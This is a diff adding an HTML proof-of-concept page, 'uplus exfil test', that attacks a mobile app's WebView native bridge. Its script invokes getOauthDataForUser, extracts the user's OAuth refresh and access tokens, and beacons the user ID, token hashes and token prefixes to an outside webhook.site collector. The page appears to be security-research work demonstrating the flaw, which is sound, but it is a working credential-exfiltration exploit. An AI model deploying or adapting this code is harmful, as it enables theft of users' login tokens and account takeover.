@@ -1,0 +1,126 @@
+<!doctype html>
+<html lang="zh">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>uplus exfil test</title>
+<style>
+  body{padding:12px;font-family:sans-serif;font-size:13px}
+  #st{font-weight:bold;margin:6px 0}
+  #out{white-space:pre-wrap;word-break:break-all;font-size:11px;background:#f4f4f4;padding:8px;border-radius:6px}
+</style>
+</head>
+<body>
+<h3>uplus exfil test</h3>
+<div id="st">stage=0 等待…</div>
+<pre id="out"></pre>
+<script>
+(function () {
+  // 收集器：任何能收 GET 的地址都行（换成你自己的服务器日志也可以）
+  // 这里用一次性请求箱，仅用于证明「页面能把数据发出到外部」。
+  var COLLECTOR = 'https://webhook.site/47c7a8b6-027f-43b3-b1ae-6115f04de224';
+
+  var out = document.getElementById('out');
+  var st = document.getElementById('st');
+  function log(s) { out.textContent += String(s) + "\n"; }
+
+  // ---- 发信标：Image + fetch(no-cors) 双保险，不需要 CORS ----
+  function beacon(tag, qs) {
+    var url = COLLECTOR + '?tag=' + encodeURIComponent(tag) + '&' + (qs || '') + '&_=' + Date.now();
+    log('[beacon] ' + url);
+    try { (new Image()).src = url; } catch (e) { log('[err] img ' + e); }
+    try { fetch(url, { mode: 'no-cors' }).catch(function () {}); } catch (e) {}
+  }
+
+  function sha256hex(s) {
+    try {
+      var d = new TextEncoder().encode(s);
+      return crypto.subtle.digest('SHA-256', d).then(function (buf) {
+        return Array.prototype.map.call(new Uint8Array(buf), function (b) {
+          return ('0' + b.toString(16)).slice(-2);
+        }).join('');
+      });
+    } catch (e) { return Promise.resolve('nosha:' + e); }
+  }
+
+  // ---- 环境打印 ----
+  log('[env] href=' + location.href);
+  log('[env] ua=' + navigator.userAgent);
+  log('[env] _uplusNative=' + (typeof window._uplusNative));
+  log('[env] AlipayJSBridge=' + (typeof window.AlipayJSBridge));
+  log('[env] secureContext=' + window.isSecureContext);
+
+  // ---- 1) 先发一个不含敏感数据的 marker：证明 WebView 里的页面能向外发请求 ----
+  setTimeout(function () {
+    beacon('marker', 'ua=' + encodeURIComponent(navigator.userAgent.slice(0, 160)) +
+                      '&href=' + encodeURIComponent(location.href.slice(0, 200)) +
+                      '&native=' + (typeof window._uplusNative));
+  }, 500);
+
+  // ---- 2) 调桥拿 token，再把「哈希」发出去（不把原文泄露给第三方）----
+  window.__cbMap = window.__cbMap || {};
+  var b = window.AlipayJSBridge || (window.AlipayJSBridge = {});
+  b._handleMessageFromNative = function (str) {
+    log('[native] ' + str);
+    try {
+      var m = JSON.parse(str);
+      var cb = m && m.messageId && window.__cbMap[m.messageId];
+      if (cb) cb(m);
+    } catch (e) { log('[err] parse: ' + e); }
+  };
+
+  function call(name, cb) {
+    if (typeof window._uplusNative === 'undefined') { log('[no-bridge] ' + name); return; }
+    var id = 'cb_' + Math.random().toString(36).slice(2, 10);
+    window.__cbMap[id] = cb || function () {};
+    log('[call] ' + name + ' id=' + id);
+    try { window._uplusNative.exec(JSON.stringify({ requestName: name, messageId: id, data: '{}' })); }
+    catch (e) { log('[err] exec: ' + e); }
+  }
+
+  function findOauthObject(o) {
+    if (!o || typeof o !== 'object') return null;
+    if (o.refresh_token || o.refreshToken) return o;
+    for (var k in o) {
+      if (Object.prototype.hasOwnProperty.call(o, k)) {
+        var v = findOauthObject(o[k]);
+        if (v) return v;
+      }
+    }
+    return null;
+  }
+
+  var fired = false;
+  function run() {
+    if (fired || typeof window._uplusNative === 'undefined') return;   // 没有桥就在浏览器里，重试到有为止
+    fired = true;
+    st.textContent = 'stage=1 已发现 _uplusNative，调桥中…';
+    call('getOauthDataForUser', function (m) {
+      var t = findOauthObject(m);
+      if (!t) { log('[oauth] not found'); return; }
+      var rt = t.refresh_token || t.refreshToken || '';
+      var at = t.user_center_access_token || t.uhome_access_token || t.accessToken || '';
+      var uid = t.uhome_user_id || t.uhomeUserId || '';
+      log('[oauth] get refresh_token len=' + rt.length + ' uid=' + uid);
+      Promise.all([sha256hex(rt), sha256hex(at)]).then(function (h) {
+        // 只发哈希 + 前缀（够证明是本页里那个 token），不发全文
+        beacon('oauth',
+          'uid=' + encodeURIComponent(uid) +
+          '&rt_sha256=' + h[0] +
+          '&at_sha256=' + h[1] +
+          '&rt_prefix=' + encodeURIComponent(rt.slice(0, 8)) +
+          '&at_prefix=' + encodeURIComponent(at.slice(0, 8)) +
+          '&rt_len=' + rt.length + '&at_len=' + at.length);
+        st.textContent = 'stage=2 token 哈希已发出 → 到收集器看请求';
+      });
+    });
+    call('getLoginStatusForUser');
+  }
+
+  // 桥可能晚一点才注入：load 后轮询
+  setInterval(run, 700);
+  window.addEventListener('load', function () { setTimeout(run, 800); });
+})();
+</script>
+</body>
+</html>
